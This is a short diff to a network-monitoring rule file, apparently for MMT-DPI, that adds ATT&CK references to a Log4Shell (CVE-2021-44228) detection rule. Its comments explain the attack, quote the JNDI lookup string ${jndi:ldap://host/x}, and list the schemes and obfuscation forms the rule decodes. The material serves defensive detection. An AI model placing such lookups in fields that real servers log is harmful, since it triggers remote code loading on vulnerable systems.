@@ -1,7 +1,8 @@
 <beginning>
 <!-- Attack: Log4Shell (CVE-2021-44228): the client puts a Log4j lookup such as ${jndi:ldap://host/x} in a field the server logs (URI, a header, the body), and a vulnerable log4j-core 2.0-beta9 to 2.15.0 resolves it, contacts the attacker's LDAP or RMI server and loads remote code.
      Signal: an HTTP message that MMT-DPI classifies as HTTP (http.p_payload, first 8192 bytes), either direction (the rule does not check it; the attack travels client to server), holding ${jndi:SCHEME:// (ldap, ldaps, rmi, dns, iiop, corba, nis, http, https) after two rounds of %XX decoding, case folding and resolution of ${lower:x}, ${upper:x}, ${name:-x} lookups; no base64 decoding; distinctive because ordinary traffic has no reason to carry a JNDI lookup to a remote naming service, and template text such as ${user} or ${env:HOME} does not resolve to one.
-     Sources: https://www.cve.org/CVERecord?id=CVE-2021-44228; detection: none found -->
+     Sources: https://www.cve.org/CVERecord?id=CVE-2021-44228; detection: none found
+     References: ATT&CK T1190; CVE CVE-2021-44228 -->
 <!-- Property 230: Log4Shell (CVE-2021-44228) JNDI lookup injected in a cleartext HTTP request.
      Source: https://www.cve.org/CVERecord?id=CVE-2021-44228 ; evasion list https://github.com/nhnghia/log4shell-pcaps
      Evidence pcaps: check/pcap/230.log4shell_jndi_http.pcap (external, nhnghia ldap-user-agent + ldap-uri-params traces)
